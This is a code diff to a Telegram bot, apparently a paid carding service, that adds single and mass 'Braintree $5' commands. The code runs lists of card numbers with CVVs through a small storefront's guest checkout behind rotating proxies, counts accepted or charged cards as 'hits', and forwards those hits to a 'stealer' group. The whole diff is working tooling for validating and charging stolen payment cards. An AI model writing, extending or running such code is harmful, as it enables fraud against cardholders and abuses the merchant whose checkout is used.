@@ -49,6 +49,7 @@ from database import (
 from loadbalancer.engine_pool import ShopifyEnginePool
 from loadbalancer import error_taxonomy as _tax
 from st_auth import run_check as st_run_check, classify as st_classify, should_retry as st_should_retry
+from braintree5 import run_check as bt_run_check, classify as bt_classify, should_retry as bt_should_retry
 
 import concurrent.futures
 import functools
@@ -204,6 +205,10 @@ _GATE_MAX_OVERRIDES: dict[str, int] = {
     # concurrency gets the IP/account pattern rate-limited or blocked.
     "st": 3,
     "mst": 5,  # matches _MST_CONCURRENCY -- /mst runs this many cards at once
+    # braintree5.py: ~15 sequential NetSuite steps per card against one small
+    # storefront -- same concurrency nullpie_v1 tuned for this site.
+    "b3": 5,
+    "mb3": 2,
 }
 _gate_sems: dict[str, asyncio.Semaphore] = {}
 _draining_heavy_tasks: set[asyncio.Task] = set()
@@ -942,6 +947,8 @@ _GATES = {
     "sktxt": "𝗠𝗮𝘀𝘀 𝗦𝗸",
     "st":  "𝗦𝘁𝗿𝗶𝗽𝗲 𝗔𝘂𝘁𝗵",
     "mst": "𝗠𝗮𝘀𝘀 𝗦𝘁𝗿𝗶𝗽𝗲 𝗔𝘂𝘁𝗵",
+    "b3":  _sb("Braintree $5"),
+    "mb3": _sb("Mass Braintree $5"),
 }
 
 async def _gate_allowed(message: types.Message, gate: str) -> bool:
@@ -4798,6 +4805,386 @@ async def mst_handler(message: types.Message):
         await _send_file("All Stripe Auth Results", E_MSH_FULL, "st_all", rows)
 
 
+# --- Braintree $5 (/b3, /mb3) ----------------------------------------------
+# NetSuite/Carbon2Cobalt checkout gate (braintree5.py): guest account ->
+# address -> Braintree token -> order submit, ~15 sequential steps. Returns
+# a dict, not a string -- CHARGED (order placed) and LIVE (gateway accepted
+# the card, refused it for funds/do-not-honor -- still a hit, the card is
+# real) both count as a hit, matching the sk gate's CHARGED/APPROVED
+# convention. DECLINED/ERROR are final, non-hit outcomes.
+
+def _bt_label(result: dict) -> str:
+    status = str((result or {}).get("status", "")).upper()
+    return "APPROVED" if status == "LIVE" else (status or "ERROR")
+
+
+def _bt_hit(label: str) -> bool:
+    return label in ("CHARGED", "APPROVED")
+
+
+def _bt_clean_response(result: dict) -> str:
+    return str((result or {}).get("response") or "UNKNOWN")[:200]
+
+
+def _bt_check_one(card: str, proxy_urls: list[str], max_retries: int = 3) -> dict:
+    """Blocking: check one card, rotating proxies on each retryable failure.
+    Runs inside _safe_heavy -- never call directly from the event loop."""
+    result = {"status": "ERROR", "response": "no proxy"}
+    for attempt in range(max_retries):
+        proxy_url = proxy_urls[attempt % len(proxy_urls)]
+        result = bt_run_check(card, proxy_url)
+        if bt_classify(result) == "approved":
+            break
+        if not bt_should_retry(result):
+            break
+        time.sleep(random.uniform(1.0, 2.0))
+    return result
+
+
+def _bt_rs(card: str, label: str, result: dict, bi: dict) -> dict:
+    """Shape a braintree5 result into the rs dict the stealer builders expect."""
+    return {
+        "card": card,
+        "status": label,
+        "response": _bt_clean_response(result),
+        "price": str((result or {}).get("price") or "N/A"),
+        "gate": "Braintree $5",
+        "time": str((result or {}).get("time") or ""),
+        "bin_info": bi or {},
+    }
+
+
+def _bt_result_html(card: str, label: str, result: dict, bi: dict, user) -> str:
+    out_resp = html.escape(_bt_clean_response(result))
+    out_time = _ms_to_sec(str((result or {}).get("time") or ""))
+    price = html.escape(str((result or {}).get("price") or "N/A"))
+    b6 = html.escape(str(bi.get("bin", "") or card[:6]))
+    scheme = html.escape(str(bi.get("scheme", "Unknown")).upper())
+    btype = html.escape(str(bi.get("type", "Unknown")).upper())
+    bank = html.escape(str(bi.get("bank", "Unknown")))
+    country = html.escape(_country_name(bi.get("country", "Unknown")))
+    cflag_html = _country_flag_html(bi)
+    status_icon = E_HIT_OK if _bt_hit(label) else E_HIT_BAD
+    who = _checked_by_html(user)
+    return (
+        f"{ui_head(_sb('Braintree $5'), E_GATE)}\n\n"
+        f"{ui_kv(_sb('Card'), f'<code>{html.escape(card)}</code>', mono=False)}\n"
+        f"{ui_kv(_sb('Status'), f'<code>{label}</code> {status_icon}', mono=False)}\n"
+        f"{ui_kv(_sb('Response'), f'<code>{out_resp}</code>', mono=False)}\n\n"
+        f"{ui_kv('Bin', f'{b6} - {scheme} - {btype}')}\n"
+        f"{ui_kv('Bank', bank)}\n"
+        f"{ui_kv('Country', f'{country}{cflag_html}', mono=False)}\n\n"
+        f"{ui_kv('Time', out_time)}\n"
+        f"{ui_kv('Price', price)}\n"
+        f"{ui_kv(_sb('Checked by'), who, mono=False)}"
+    )
+
+
+async def _notify_bt_hit(message: types.Message, card: str, label: str,
+                         result: dict, bi: dict) -> None:
+    """Post a hit card in the user's chat, pin it, and forward to the stealer
+    group. Runs off the check loop so a flood-wait never stalls the run."""
+    try:
+        rs = _bt_rs(card, label, result, bi)
+        hit_msg = None
+        for _ in range(3):
+            try:
+                hit_msg = await message.reply(
+                    _bt_result_html(card, label, result, bi, message.from_user),
+                    parse_mode="HTML", disable_web_page_preview=True)
+                break
+            except RetryAfter as e:
+                await asyncio.sleep(float(
+                    getattr(e, "timeout", None)
+                    or getattr(e, "retry_after", None) or 2.0))
+            except Exception:
+                break
+        if hit_msg is not None:
+            await _pin_quietly(message.bot, _chat_id(message), hit_msg)
+        await forward_stealer_hit(
+            message.bot, card, rs, message.from_user.username or "", gate="mb3",
+            pin_approved=True)
+        await _send_promo_hit(
+            message.bot, message.from_user.username, message.from_user.first_name,
+            rs["price"], rs["response"], gate=_sb("Braintree $5"),
+            force=True, status=label)
+        if label == "CHARGED":
+            try:
+                await asyncio.to_thread(
+                    record_charge, message.from_user.id,
+                    message.from_user.username, message.from_user.first_name)
+            except Exception:
+                pass
+    except Exception:
+        pass
+
+
+async def b3_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+    if not await _gate_allowed(message, "b3"):
+        return
+    if not get_settings().get("bot_enabled", True):
+        await message.reply(
+            f"{ui_head(_sb('Braintree $5'), E_FAIL)}\n\n{ui_note(_sb('Bot is currently OFF'))} {E_WARN}",
+            parse_mode="HTML",
+        )
+        return
+
+    args = message.text.split(maxsplit=1) if message.text else []
+    raw = args[1].strip() if len(args) > 1 else ""
+    card = _parse_card(raw) if raw else None
+    if not card:
+        await message.reply(
+            f"<b>{_sb('Braintree $5')} {E_GATES_D}\n{SEP}\n"
+            f"{_sb('Usage')} • <code> /b3 CC|MM|YY|CVV </code></b>",
+            parse_mode="HTML",
+        )
+        return
+
+    uid = message.from_user.id
+    proxies_raw = await _proxy_candidates_raw_async(uid)
+    proxy_urls = [p for p in (format_proxy(p) for p in proxies_raw) if p]
+    if not proxy_urls:
+        await message.reply(
+            f"{ui_head(_sb('Braintree $5'), E_WARN)}\n\n"
+            f"{ui_note(_sb('Add proxy with /proxy'))}",
+            parse_mode="HTML",
+        )
+        return
+
+    lock = _get_user_lock(uid)
+    if lock.locked():
+        await message.reply(
+            f"{ui_head(_sb('Braintree $5'), E_WARN)}\n\n"
+            f"{ui_note('A check is already running - please wait')} {E_LOADING}",
+            parse_mode="HTML",
+        )
+        return
+
+    async with lock:
+        status_msg = await message.reply(
+            f"{ui_head(_sb('Braintree $5'), E_DIAMOND)}\n\n"
+            f"{ui_kv(_sb('Card'), card)}\n\n{_sb('Status')} : {_sb('Checking')}... {E_CHECKING}",
+            parse_mode="HTML",
+        )
+        bin_task = asyncio.create_task(lookup_bin_info(card))
+        try:
+            result = await _safe_heavy(
+                "b3", _bt_check_one, card, proxy_urls, timeout=300.0,
+            )
+            label = _bt_label(result)
+            try:
+                bi = await asyncio.wait_for(bin_task, timeout=5.0) or {}
+            except Exception:
+                bi = {}
+                bin_task.cancel()
+            user = message.from_user
+            await status_msg.edit_text(
+                _bt_result_html(card, label, result, bi, user),
+                parse_mode="HTML", disable_web_page_preview=True,
+            )
+            if _bt_hit(label):
+                await _pin_quietly(message.bot, _chat_id(message), status_msg)
+                rs = _bt_rs(card, label, result, bi)
+                _spawn_background(forward_stealer_hit(
+                    message.bot, card, rs,
+                    user.username or "", gate="b3", pin_approved=True))
+                _spawn_background(_send_promo_hit(
+                    message.bot, user.username, user.first_name,
+                    rs["price"], rs["response"], gate=_sb("Braintree $5"),
+                    force=True, status=label))
+                if label == "CHARGED":
+                    _spawn_background(asyncio.to_thread(
+                        record_charge, user.id, user.username, user.first_name))
+        except asyncio.TimeoutError:
+            bin_task.cancel()
+            await status_msg.edit_text(
+                f"{ui_head(_sb('Braintree $5'), E_WARN)}\n\n"
+                f"{ui_note('Check timed out - try again')}",
+                parse_mode="HTML",
+            )
+        except Exception as e:
+            bin_task.cancel()
+            await status_msg.edit_text(
+                f"{ui_head(_sb('Braintree $5'), E_FAIL)}\n\n{ui_kv('Error', _safe_err(e, 200))}",
+                parse_mode="HTML",
+            )
+
+
+async def mb3_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+    if not await _gate_allowed(message, "mb3"):
+        return
+    if not get_settings().get("bot_enabled", True):
+        await message.reply(
+            f"{ui_head(_sb('Mass Braintree $5'), E_FAIL)}\n\n{ui_note(_sb('Bot is currently OFF'))} {E_WARN}",
+            parse_mode="HTML",
+        )
+        return
+
+    args = message.text.split(maxsplit=1) if message.text else []
+    mass_limit = await asyncio.to_thread(_get_mass_limit)
+    if len(args) > 1 and args[1].strip():
+        source_text = args[1].strip()
+    elif message.reply_to_message and message.reply_to_message.document:
+        source_text = await _read_reply_document_text(message)
+    else:
+        await message.reply(
+            f"<b>{_sb('Mass Braintree $5')} {E_GATES_D}\n{SEP}\n"
+            f"{_sb('Usage')} • <code> /mb3 CC|MM|YY|CVV Or File </code></b>",
+            parse_mode="HTML",
+        )
+        return
+
+    cards, truncated = extract_cards_from_text(source_text, limit=mass_limit)
+    if not cards:
+        await message.reply(
+            f"{ui_head(_sb('Mass Braintree $5'), E_FAIL)}\n\n{ui_note('No valid cards found')}",
+            parse_mode="HTML",
+        )
+        return
+
+    uid = message.from_user.id
+    proxies_raw = await _proxy_candidates_raw_async(uid)
+    proxy_urls = [p for p in (format_proxy(p) for p in proxies_raw) if p]
+    if not proxy_urls:
+        await message.reply(
+            f"{ui_head(_sb('Mass Braintree $5'), E_WARN)}\n\n"
+            f"{ui_note(_sb('Add proxy with /proxy'))}",
+            parse_mode="HTML",
+        )
+        return
+
+    lock = _get_user_lock(uid)
+    if lock.locked():
+        await message.reply(
+            f"{ui_head(_sb('Mass Braintree $5'), E_LOADING)}\n\n"
+            f"{ui_note('A check is already running. Wait for it to finish')}",
+            parse_mode="HTML",
+        )
+        return
+
+    _msh_stop_flags[uid] = False
+    stop_kb = _msh_stop_button(uid)
+
+    def _head(idx, total, approved, declined, errors, last_cc, last_resp, icon):
+        pct = int(idx / total * 100) if total else 0
+        safe_cc = html.escape(last_cc)
+        safe_resp = html.escape((last_resp or "")[:120])
+        return (
+            f"{ui_head(_sb('Mass Braintree $5'), E_MASS)}\n\n"
+            f"{ui_kv('Total', f'{idx}/{total}{TAB}- {pct}%')}\n"
+            f"{ui_kv('Approved', approved)}\n"
+            f"{ui_kv('Declined', declined)}\n"
+            f"{ui_kv('Errors', errors)}\n\n"
+            f"{ui_kv(_sb('Card'), f'<code>{safe_cc}</code>', mono=False)}\n"
+            f"{ui_kv(_sb('Response'), f'<code>{safe_resp}</code>', mono=False)} {icon}"
+        )
+
+    async with lock:
+        total = len(cards)
+        status_msg = await message.reply(
+            _head(0, total, 0, 0, 0, "-", "-", E_LOADING),
+            parse_mode="HTML", reply_markup=stop_kb,
+        )
+        approved = declined = errors = 0
+        rows: list[str] = []
+        hit_rows: list[str] = []
+        mass_hits: list[tuple[str, dict]] = []
+        last_edit = 0.0
+        # Sequential, one proxy per card -- every card needs its own fresh
+        # NetSuite guest session, so nothing can be shared across cards.
+        for i, card in enumerate(cards):
+            if _msh_stop_flags.get(uid):
+                break
+            card_proxies = (proxy_urls[i % len(proxy_urls):]
+                            + proxy_urls[:i % len(proxy_urls)])
+            try:
+                result = await _safe_heavy(
+                    "mb3", _bt_check_one, card, card_proxies, timeout=300.0,
+                )
+            except asyncio.TimeoutError:
+                result = {"status": "ERROR", "response": "Timed out"}
+            except Exception as e:
+                result = {"status": "ERROR", "response": _safe_err(e, 120)}
+            label = _bt_label(result)
+            resp = _bt_clean_response(result)
+            icon = E_OK if _bt_hit(label) else (E_FAIL if label == "DECLINED" else E_WARN)
+            line = f"{i + 1}. {card} | {label} | {resp}"
+            rows.append(line)
+            if _bt_hit(label):
+                approved += 1
+                hit_rows.append(line)
+                try:
+                    bi = await lookup_bin_info(card)
+                except Exception:
+                    bi = {}
+                mass_hits.append((card, _bt_rs(card, label, result, bi)))
+                _spawn_background(_notify_bt_hit(message, card, label, result, bi))
+            elif label == "DECLINED":
+                declined += 1
+            else:
+                errors += 1
+            now = time.monotonic()
+            if (i + 1) == total or now - last_edit >= _PROGRESS_EDIT_INTERVAL:
+                last_edit = now
+                if _claim_progress_edit_slot():
+                    try:
+                        await asyncio.wait_for(status_msg.edit_text(
+                            _head(i + 1, total, approved, declined, errors,
+                                  card, resp, icon),
+                            parse_mode="HTML", reply_markup=stop_kb,
+                        ), timeout=_PROGRESS_EDIT_TIMEOUT)
+                    except Exception:
+                        pass
+
+        await forward_stealer_mass_hits(
+            message.bot, mass_hits, message.from_user.username or "", gate="mb3")
+
+        stopped = _msh_stop_flags.pop(uid, False)
+        processed = len(rows)
+        pct = int(processed / total * 100) if total else 0
+        uname = (f"@{message.from_user.username}" if message.from_user.username
+                 else html.escape(message.from_user.first_name or "User"))
+        done_icon = E_WARN if stopped else E_OK
+        try:
+            await status_msg.edit_text(
+                f"{ui_head(_sb('Mass Braintree $5 Results'), done_icon)}\n\n"
+                f"{ui_kv('Total', f'{processed}/{total}{TAB}- {pct}%')}\n"
+                f"{ui_kv('Approved', approved)}\n"
+                f"{ui_kv('Declined', declined)}\n"
+                f"{ui_kv('Errors', errors)}\n"
+                f"\n{ui_kv(_sb('Checked by'), uname, mono=False, emoji=E_SPARKLE)}",
+                parse_mode="HTML",
+            )
+        except Exception:
+            pass
+
+        async def _send_file(title: str, icon: str, fname: str, lines: list[str]) -> None:
+            if not lines:
+                return
+            note = "Note: stopped by user.\n" if stopped else ""
+            if truncated:
+                note += f"Note: input exceeded limit, only first {mass_limit} cards processed.\n"
+            body = (f"Mass Braintree $5 Results\nProcessed: {processed}/{total}\n"
+                    f"Count: {len(lines)}\n" + note + "\n" + "\n".join(lines))
+            bio = io.BytesIO(body.encode("utf-8", errors="ignore"))
+            bio.name = f"@NullPiebot_{fname}.txt"
+            try:
+                await message.reply_document(
+                    types.InputFile(bio),
+                    caption=f"{ui_head(title, icon)}\n\n<b>Cards</b> : <code>{len(lines)}</code>",
+                    parse_mode="HTML",
+                )
+            except Exception:
+                logger.exception("mb3: failed to send %s file", fname)
+
+        await _send_file("Braintree $5 Hits", E_MSH_CHARGED, "b3_hits", hit_rows)
+        await _send_file("All Braintree $5 Results", E_MSH_FULL, "b3_all", rows)
+
+
 # ── Feedback (/f) ─────────────────────────────────────────────────────────
 
 _FEEDBACK_CHANNEL = ALLOWED_GROUP
@@ -8170,6 +8557,8 @@ dp.register_message_handler(sk_handler, commands=["sk"])
 dp.register_message_handler(sktxt_handler, commands=["sktxt"])
 dp.register_message_handler(st_handler, commands=["st"])
 dp.register_message_handler(mst_handler, commands=["mst"])
+dp.register_message_handler(b3_handler, commands=["b3"])
+dp.register_message_handler(mb3_handler, commands=["mb3"])
 dp.register_message_handler(clean_handler, commands=["clean"])
 dp.register_message_handler(split_handler, commands=["split"])
 dp.register_message_handler(fbin_handler, commands=["fbin"])
